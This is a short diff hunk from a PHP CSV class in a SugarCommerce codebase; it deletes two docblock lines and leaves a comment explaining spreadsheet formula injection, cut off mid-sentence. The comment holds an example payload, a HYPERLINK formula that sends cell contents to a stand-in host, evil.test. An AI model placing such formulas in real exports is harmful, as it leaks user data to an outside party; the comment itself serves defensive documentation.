@@ -13,8 +13,6 @@ declare( strict_types=1 );
 namespace SugarCommerce\Text;
 
 /**
- * Class Csv
- *
  * An export is opened in Excel, Numbers or Sheets, not parsed by a program --
  * and all three run a cell that starts with `=` as a formula. A customer
  * whose name is `=HYPERLINK("https://evil.test?"&A1,"Click")` becomes a link
